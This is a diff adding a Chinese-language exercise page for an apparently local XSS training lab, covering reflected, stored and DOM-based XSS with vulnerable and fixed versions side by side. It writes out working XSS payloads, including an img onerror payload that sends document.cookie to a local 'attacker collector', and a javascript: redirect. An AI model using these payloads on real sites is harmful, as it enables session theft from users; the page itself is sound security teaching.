@@ -1,0 +1,46 @@
+<!doctype html>
+<html lang="zh">
+<head><meta charset="utf-8"><title>第 3 章 XSS 练习</title><link rel="stylesheet" href="/common.css"></head>
+<body class="site"><main>
+<p><a href="/">返回目录</a></p>
+<h1>第 3 章 XSS 练习</h1>
+<p>每组练习都有“有漏洞版”和“修复版”。先在有漏洞版里让攻击成功，再到修复版里试同样的输入，最后打开源代码对比两者差在哪一行。</p>
+
+<h2>练习 3-1：反射型 XSS</h2>
+<div class="task">
+  <ol>
+    <li>打开 <a href="/xss/search?q=手机">有漏洞的搜索页</a>，搜索 <code>&lt;b&gt;手机&lt;/b&gt;</code>，“手机”变粗了吗？</li>
+    <li>搜索 <code>&lt;script&gt;alert('XSS')&lt;/script&gt;</code>，弹窗了吗？看看地址栏的网址：攻击者只要把这个网址发给你，你一点开就中招。</li>
+    <li>打开 <a href="/xss/search-safe?q=手机">修复版搜索页</a>，输入同样的内容。在 Elements 面板里看，<code>&lt;</code> 变成了什么？</li>
+    <li>修复的关键在 <code>server.js</code> 里的 <code>escapeHtml()</code> 函数，找到它读一读。</li>
+  </ol>
+</div>
+
+<h2>练习 3-2：存储型 XSS（留言板）</h2>
+<div class="task">
+  <ol>
+    <li>打开 <a href="board-vuln.html">有漏洞的留言板</a>，正常留一条言。</li>
+    <li>留言内容填：<code>&lt;img src=x onerror="alert('我被存进数据库了')"&gt;</code>。刷新页面，每次都会弹窗：所有看这个留言板的人都会中招。</li>
+    <li>想想为什么 <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> 这次不弹窗？（提示：用 innerHTML 插入的 script 标签不会执行，但 onerror 这种事件会。）</li>
+    <li>偷 Cookie：留言内容填下面这段，然后打开 <a href="http://127.0.0.1:9000/">攻击者收集器</a> 看看收到了什么：
+      <pre>&lt;img src=x onerror="new Image().src='http://127.0.0.1:9000/collect?d='+encodeURIComponent(document.cookie)"&gt;</pre>
+      收集器里能看到 <code>demo_token</code>，但看不到 <code>httponly_cookie</code>（如果你做过练习 2-1）。这就是 HttpOnly 的作用：XSS 偷不走它。
+    </li>
+    <li>打开 <a href="board-safe.html">修复版留言板</a>（读的是同一批留言），恶意留言变成了普通文字。</li>
+  </ol>
+</div>
+
+<h2>练习 3-3：DOM 型 XSS</h2>
+<div class="task">
+  <ol>
+    <li>打开 <a href="dom-vuln.html#小明">dom-vuln.html#小明</a>，页面显示“欢迎，小明”。</li>
+    <li>把网址 # 后面改成 <code>&lt;img src=x onerror=alert(document.domain)&gt;</code>，回车后刷新页面。</li>
+    <li>看 Network 面板和服务器终端：# 后面的内容根本没发给服务器，服务器端转义也救不了你，问题完全在前端 JS。</li>
+    <li>第二个坑：打开 <a href="dom-vuln.html?next=javascript:alert('跳转也能XSS')">dom-vuln.html?next=javascript:alert(...)</a>，点“登录后跳转”按钮。</li>
+    <li>对比 <a href="dom-safe.html#小明">修复版</a> 的代码。</li>
+  </ol>
+</div>
+
+<h2>附加：攻击者怎么把链接发给你</h2>
+<p>看看 <a href="http://127.0.0.1:9000/03-xss/lure.html">攻击者的钓鱼页</a>，里面的链接指向的都是正规网站，看起来完全可信。</p>
+</main></body></html>
